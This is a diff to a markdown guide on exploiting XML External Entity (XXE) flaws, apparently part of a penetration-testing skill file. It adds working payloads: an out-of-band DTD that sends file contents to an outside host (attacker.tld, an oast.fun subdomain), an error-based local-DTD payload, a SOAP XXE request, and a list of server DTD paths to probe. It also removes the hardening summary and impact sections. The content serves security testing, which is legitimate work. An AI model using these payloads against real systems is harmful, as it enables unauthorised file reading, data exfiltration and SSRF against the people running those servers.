@@ -86,15 +86,49 @@ XML External Entity injection is a parser-level failure that enables local file 
 ### OOB Parameter Entity
 
 ```xml
-<!DOCTYPE x [<!ENTITY % dtd SYSTEM "http://attacker.tld/evil.dtd"> %dtd;]>
+<!DOCTYPE x [<!ENTITY % dtd SYSTEM "http://<dtd-host>/evil.dtd"> %dtd;]>
 ```
 
 evil.dtd:
 ```xml
 <!ENTITY % f SYSTEM "file:///etc/hostname">
-<!ENTITY % e "<!ENTITY &#x25; exfil SYSTEM 'http://%f;.attacker.tld/'>">
+<!ENTITY % e "<!ENTITY &#x25; exfil SYSTEM 'http://%f;.<id>.oast.fun/'>">
 %e; %exfil;
 ```
+
+**Where the DTD lives.** interactsh logs hits but cannot serve your file. An
+interactsh hit on the DTD request already proves the parser resolves external
+entities (blind XXE, SSRF-grade). To exfiltrate data the DTD must be fetchable
+by the target:
+
+1. PHP/libxml: inline it — `SYSTEM "data://text/plain;base64,<base64 of evil.dtd>"`.
+2. Upload it to the target itself (attachment, avatar with a `.dtd`/`.txt` name, any feature that returns a public URL) and point `SYSTEM` there.
+3. No egress or no hosting: use a local DTD for error-based exfiltration (below).
+4. Otherwise report the proven blind XXE with the callback and say exfil needs a hosted DTD.
+
+### Error-based via a local DTD (no egress, no hosting)
+
+Redefine a parameter entity declared in a DTD already on the server so the file
+content lands in a parser error. Linux with GNOME/yelp docs:
+
+```xml
+<!DOCTYPE x [
+<!ENTITY % local SYSTEM "file:///usr/share/yelp/dtd/docbookx.dtd">
+<!ENTITY % ISOamso '
+<!ENTITY &#x25; file SYSTEM "file:///etc/hostname">
+<!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///nonexistent/&#x25;file;&#x27;>">
+&#x25;eval;
+&#x25;error;
+'>
+%local;
+]>
+<x/>
+```
+
+Other candidates (try each path; a "file not found" vs a different error tells
+you which exists): `/usr/share/xml/fontconfig/fonts.dtd` (entity `expr`),
+`/usr/share/xml/scrollkeeper/dtds/scrollkeeper-omf.dtd` (`url.attribute.class`),
+Windows `C:\Windows\System32\wbem\xml\cim20.dtd` (`SuperClass`).
 
 ## Key Vulnerabilities
 
@@ -151,14 +185,18 @@ Targets: transform endpoints, reporting engines (XSLT/Jasper/FOP), xml-styleshee
 
 ### SOAP
 
+A DOCTYPE is only legal before the root element, so it goes above the envelope
+and the entity is used inside a field the response echoes:
+
 ```xml
+<?xml version="1.0"?>
+<!DOCTYPE soap:Envelope [<!ENTITY xxe SYSTEM "file:///etc/hostname">]>
 <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
-  <soap:Body>
-    <!DOCTYPE d [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
-    <d>&xxe;</d>
-  </soap:Body>
+  <soap:Body><getUser><id>&xxe;</id></getUser></soap:Body>
 </soap:Envelope>
 ```
+
+Parsers that reject a DOCTYPE in SOAP may still honour XInclude inside the body.
 
 ### SAML
 
@@ -183,27 +221,12 @@ Targets: transform endpoints, reporting engines (XSLT/Jasper/FOP), xml-styleshee
 4. **Escalate** - Targeted file/SSRF payloads
 5. **Validate parity** - Same parser options must hold across REST, SOAP, SAML, file uploads, and background jobs
 
-## Validation
-
-1. Provide a minimal payload proving parser capability (DOCTYPE/XInclude/XSLT)
-2. Demonstrate controlled access (file path or internal URL) with reproducible evidence
-3. Confirm blind channels with OAST and correlate to the triggering request
-4. Show cross-channel consistency (e.g., same behavior in upload and SOAP paths)
-5. Bound impact: exact files/data reached or internal targets proven
-
 ## False Positives
 
 - DOCTYPE accepted but entities not resolved and no transclusion reachable
 - Filters or sandboxes that emit entity strings literally (no IO performed)
 - Mocks/stubs that simulate success without network/file access
 - XML processed only client-side (no server parse)
-
-## Impact
-
-- Disclosure of credentials/keys/configs, code, and environment secrets
-- Access to cloud metadata/token services and internal admin panels
-- Denial of service via entity expansion or slow external resources
-- Code execution via XSLT/expect:// in insecure stacks
 
 ## Pro Tips
 
@@ -252,13 +275,10 @@ More in `exploitation/advanced_techniques` (XXE — advanced) and
 ## Proof standard (Baz)
 
 - Harmless file read (`/etc/hostname`) or an OOB hit with your unique token; the full XML you sent.
-- For blind: your DTD file contents and the listener log showing the exfiltrated value.
+- For blind: your DTD file contents and the listener log showing the exfiltrated value (or, with no hosted DTD, the DTD-fetch callback alone, reported as blind XXE).
+- Name every path that parses the same XML (upload, SOAP, import, SAML) where it reproduces.
 
 ## Triage reality
 
 - Low: entity expansion without file/SSRF reach ("billion laughs" DoS — usually out of scope).
 - High/critical: file read, SSRF to internal/metadata, especially pre-auth.
-
-## Summary
-
-XXE is eliminated by hardening parsers: forbid DOCTYPE, disable external entity resolution, and disable network access for XML processors and transformers across every code path.
